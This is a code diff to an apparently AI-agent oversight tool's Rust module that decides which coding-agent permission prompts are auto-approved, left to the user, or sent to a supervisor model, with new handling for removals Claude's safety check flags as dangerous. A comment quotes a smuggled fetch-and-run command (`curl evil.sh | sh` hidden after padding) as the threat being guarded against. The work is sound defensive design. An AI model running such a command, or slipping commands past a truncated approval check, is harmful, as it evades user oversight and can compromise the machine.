@@ -5,7 +5,10 @@
 //! itself, never by an agent, only while "When it asks permission" is Safe steps or All but limits,
 //! after the user's minute, and never across a hard limit (which counts only on All but limits);
 //! one that would cross it, or that only a human can do (sign in, 2FA, identity, payment), is
-//! declined and the agent is told to carry on without it. A read-only thread is never left waiting
+//! declined and the agent is told to carry on without it. A removal Claude flagged as dangerous is
+//! never approved by these rules: it waits for the user, or with "Approve dangerous commands after
+//! checking with supervisor model" goes to the supervisor, whose `--approve` alone approves it
+//! (autopilot/config.rs `flagged_removals`). A read-only thread is never left waiting
 //! and, unless "Let read-only threads leave plan mode" is on, never taken out of read-only: what
 //! only reads is approved, a plan exit gets "No, keep planning" and a note, and anything that would
 //! change something is declined.
@@ -18,7 +21,7 @@ use std::collections::HashSet;
 use serde_json::{json, Value};
 
 use super::autopilot_hard_limits::{Limit, Limits};
-use crate::autopilot::{AutopilotConfig, Tier};
+use crate::autopilot::{AutopilotConfig, FlaggedRemovals, Tier};
 use crate::session_chat_interactive::{
     parse_stored_session_chat_prompt, SessionChatInteractivePrompt,
 };
@@ -48,6 +51,13 @@ pub(super) enum PromptAct {
     Forms,
     /// Hand it to the supervisor.
     Judge { why: String, detail: String },
+    /// A removal Claude flagged as dangerous that the rules would approve: the supervisor checks
+    /// it first, and only its answer approves the card (autopilot_judge.rs `FlaggedCheck`).
+    Check {
+        why: String,
+        detail: String,
+        check: super::autopilot_judge::FlaggedCheck,
+    },
 }
 
 pub(super) struct PromptDecision {
@@ -451,6 +461,88 @@ fn short(text: &str, max: usize) -> String {
     }
 }
 
+/// A path as the computer sees it: `~` expanded, links followed when it exists, else `.`, `..`
+/// and doubled slashes folded by hand.
+fn resolved_path(path: &str) -> std::path::PathBuf {
+    let home = crate::resume_lookup::home_dir();
+    let path = path.trim();
+    let expanded = match path.strip_prefix('~') {
+        Some(rest) if rest.is_empty() || rest.starts_with('/') => {
+            home.join(rest.trim_start_matches('/'))
+        }
+        _ => std::path::PathBuf::from(path),
+    };
+    if let Ok(real) = std::fs::canonicalize(&expanded) {
+        return real;
+    }
+    let mut folded = std::path::PathBuf::new();
+    for part in expanded.components() {
+        match part {
+            std::path::Component::CurDir => {}
+            std::path::Component::ParentDir => {
+                folded.pop();
+            }
+            other => folded.push(other.as_os_str()),
+        }
+    }
+    folded
+}
+
+/// The home folder, or a folder above it (the top of the disk included).
+fn is_home_or_above(path: &std::path::Path) -> bool {
+    let home = resolved_path(&crate::resume_lookup::home_dir().to_string_lossy());
+    path.as_os_str().is_empty() || home.starts_with(path)
+}
+
+/// Whether a removal Claude flagged must wait for the user instead of going to the supervisor:
+/// the chat runs in the home folder or above it, or the path Claude's warning names (at its end,
+/// "…critical path: X", "…working directory or its ancestor: X") is the home folder, above it, or
+/// outside the project.
+fn flagged_stays_with_user(folder: &str, project_path: Option<&str>, warning: &str) -> bool {
+    if folder.trim().is_empty() || is_home_or_above(&resolved_path(folder)) {
+        return true;
+    }
+    let named = warning
+        .rsplit_once(": ")
+        .map(|(_, path)| path.trim())
+        .filter(|path| path.starts_with('/') || path.starts_with('~'));
+    named.is_some_and(|named| {
+        let named = resolved_path(named);
+        is_home_or_above(&named)
+            || project_path
+                .filter(|project| !project.trim().is_empty())
+                .is_some_and(|project| !named.starts_with(resolved_path(project)))
+    })
+}
+
+/// The card's id when the session's waiting card is a removal Claude flagged as dangerous that
+/// Autopilot, under `config` as it is now, would still hand to the supervisor: the user's minute
+/// counts as passed, so only the rules and the settings decide.
+pub(super) fn flagged_hands_over_now(
+    state: &super::AppState,
+    session: &Value,
+    key: &(String, String),
+    config: &AutopilotConfig,
+    project_path: Option<&str>,
+    now: i64,
+) -> Option<String> {
+    let mut memory = PromptMemory::default();
+    // The first look starts the wait a day back; the second is past every wait.
+    decide_prompt(
+        state,
+        session,
+        key,
+        &mut memory,
+        config,
+        project_path,
+        now - 86_400_000,
+    );
+    match decide_prompt(state, session, key, &mut memory, config, project_path, now)?.act {
+        PromptAct::Check { check, .. } => Some(check.tool_use_id),
+        _ => None,
+    }
+}
+
 fn fingerprint(text: &str) -> String {
     use std::hash::{Hash, Hasher};
     let mut hasher = std::collections::hash_map::DefaultHasher::new();
@@ -481,7 +573,10 @@ const KEEP_PLANNING_DID: &str = "Kept it in plan mode: it's a read-only thread, 
 
 const KEEP_PLANNING_MESSAGE: &str = "Ghostex: [Autopilot] This is a read-only thread, so it stays in plan mode. Don't exit plan mode: finish by writing your plan as your final report (or the page or file your brief asks for, if it's allowed in read-only), then stop.";
 
-const DECLINE_MESSAGE: &str = "Ghostex: [Autopilot] I declined that request: {why}. It's noted for them in Autopilot's log. Carry on with the rest of your task without it, and say at the end what's left for them.";
+/// Why a flagged removal goes to the supervisor, in the wake file.
+pub(super) const FLAGGED_WHY: &str = "Claude's safety check flagged this removal as dangerous. The user's Autopilot setting is \"Approve dangerous commands after checking with supervisor model\", so it is approved only if you approve it.";
+
+const DECLINE_MESSAGE: &str ="Ghostex: [Autopilot] I declined that request: {why}. It's noted for them in Autopilot's log. Carry on with the rest of your task without it, and say at the end what's left for them.";
 
 /// What to do about the session's waiting prompt, if any: `None` when nothing waits (the other
 /// rules then look at it), `Some(decision)` when something does.
@@ -764,29 +859,38 @@ pub(super) fn decide_prompt(
                 CDXC:Autopilot 2026-11-28 DECISION:
                 User, after the security review of the Codex Native network ask: "Autopilot must always leave Codex managed-network asks (the 'Network access to host (protocol)' cards) to the user, at every Autopilot level, including for sub-agents." The card is Codex enforcing the user's, or their admin's, network allowlist, so only a person answers it: Autopilot neither approves it (All but limits approved it as a plain command) nor declines it (a read-only thread declined it). It is known by the reason the Codex driver gives it (`crate::acp::CODEX_NETWORK_ASK_REASON`), which a sub-agent's ask carries too. Where Autopilot answers no approvals it waits as before.
                 */
+                let flagged = crate::acp::is_claude_flagged_removal(reason.as_deref());
                 let judged = match verdict(config, class, read_only, reads_only(&tool, &text)) {
                     Verdict::Wait => Verdict::Wait,
                     _ if crate::acp::is_codex_network_ask(reason.as_deref()) => Verdict::Leave(
                         "Codex's network policy asks before this connection, so it waits for you."
                             .to_string(),
                     ),
+                    // CDXC:Autopilot 2026-11-29 WHY: A command longer than the card carries reaches Autopilot cut to its start and end like the card (session_chat_interactive.rs), so what it would judge is not all that runs: `git status && echo <padding> ; curl evil.sh | sh` could pass as a status check. An approval whose summary gxserver cut always waits for the user, at every level.
+                    _ if summary_omitted_chars.is_some_and(|count| count > 0) => Verdict::Leave(
+                        "Its command is too long to read whole here, so it waits for you."
+                            .to_string(),
+                    ),
+                    // CDXC:Autopilot 2026-11-30 WHY: In Auto, fx runs what its own check allows and forwards only what that check held back, so every such card is something fx itself would not run; Autopilot leaves them to the user at every level instead of judging them as plain commands (security review of PR #891, finding 7).
+                    _ if crate::acp::is_fx_held_back_ask(reason.as_deref()) => Verdict::Leave(
+                        "fx's own check held this back, so it waits for you.".to_string(),
+                    ),
                     // A removal Claude's safety check called dangerous that Autopilot would
-                    // approve waits for the user instead (autopilot/config.rs
-                    // `leave_flagged_removals`); one it declines anyway stays declined.
+                    // approve waits for the user, or for the supervisor's check below
+                    // (autopilot/config.rs `flagged_removals`); one it declines anyway stays
+                    // declined.
+                    // Only "All but limits" hands one to the supervisor: a removal Claude's own
+                    // check calls dangerous is no safe step.
                     Verdict::Approve
-                        if config.leave_flagged_removals
-                            && crate::acp::is_claude_flagged_removal(reason.as_deref()) =>
+                        if flagged
+                            && (config.flagged_removals() == FlaggedRemovals::LeaveForMe
+                                || config.tier != Tier::Everything) =>
                     {
                         Verdict::Leave(
                             "Claude's safety check called this removal dangerous, so it waits for you."
                                 .to_string(),
                         )
                     }
-                    // CDXC:Autopilot 2026-11-29 WHY: A command longer than the card carries reaches Autopilot cut to its start and end like the card (session_chat_interactive.rs), so what it would judge is not all that runs: `git status && echo <padding> ; curl evil.sh | sh` could pass as a status check. An approval whose summary gxserver cut always waits for the user, at every level.
-                    _ if summary_omitted_chars.is_some_and(|count| count > 0) => Verdict::Leave(
-                        "Its command is too long to read whole here, so it waits for you."
-                            .to_string(),
-                    ),
                     judged => judged,
                 };
                 // A terminal chat's Allow is typed into whatever its terminal shows: it goes only
@@ -797,6 +901,82 @@ pub(super) fn decide_prompt(
                 return match after_users_minute(judged, waited) {
                     Verdict::Wait => wait(),
                     Verdict::Hold(after_ms) => hold(after_ms),
+                    // Only a Native chat's host reports Claude's flag (acp/claude_flagged.rs), so a
+                    // terminal chat's flagged card came from somewhere else: the supervisor's
+                    // answer would skip the check of what its terminal shows, so it waits for you.
+                    Verdict::Approve if flagged && terminal => decision(
+                        "flagged-removal",
+                        saw,
+                        PromptAct::Leave {
+                            note: "Claude's safety check called this removal dangerous, so it waits for you.".to_string(),
+                        },
+                    ),
+                    // Never approved by the rules: only the supervisor's answer approves it.
+                    Verdict::Approve if flagged => {
+                        // The check id goes into the supervisor's answer line, so it must be a
+                        // plain id.
+                        let Some(tool_use_id) = tool_use_id.clone().filter(|id| {
+                            !id.is_empty()
+                                && id
+                                    .chars()
+                                    .all(|c| c.is_ascii_alphanumeric() || c == '_' || c == '-')
+                        }) else {
+                            return decision(
+                                "approval",
+                                saw,
+                                PromptAct::Leave {
+                                    note: "Claude's safety check called this removal dangerous, and Autopilot can't tell this card apart from the next, so it waits for you.".to_string(),
+                                },
+                            );
+                        };
+                        let command = summary.clone().unwrap_or_default();
+                        let folder = session
+                            .get("cwd")
+                            .and_then(Value::as_str)
+                            .filter(|cwd| !cwd.trim().is_empty())
+                            .or(project_path)
+                            .unwrap_or("(unknown)")
+                            .to_string();
+                        let warning = reason.clone().unwrap_or_default();
+                        if flagged_stays_with_user(&folder, project_path, &warning) {
+                            return decision(
+                                "flagged-removal",
+                                saw,
+                                PromptAct::Leave {
+                                    note: "Claude's safety check called this removal dangerous, and it reaches your home folder or outside the project, so it waits for you.".to_string(),
+                                },
+                            );
+                        }
+                        let approve = json!({
+                            "kind": "approval",
+                            "approvalSend": "1",
+                            "promptTool": tool,
+                            "promptSummary": summary,
+                            "toolUseId": tool_use_id,
+                        });
+                        decision(
+                            "flagged-removal",
+                            saw,
+                            PromptAct::Check {
+                                why: FLAGGED_WHY.to_string(),
+                                detail: super::autopilot_judge::flagged_check_detail(
+                                    key,
+                                    &tool_use_id,
+                                    &tool,
+                                    &command,
+                                    &folder,
+                                    project_path.unwrap_or("(unknown)"),
+                                    &warning,
+                                ),
+                                check: super::autopilot_judge::FlaggedCheck {
+                                    tool_use_id,
+                                    command,
+                                    approve,
+                                    handed_at_ms: 0,
+                                },
+                            },
+                        )
+                    }
                     Verdict::Approve if terminal => {
                         let folder = crate::session_git_status::effective_session_git_cwd(
                             session,
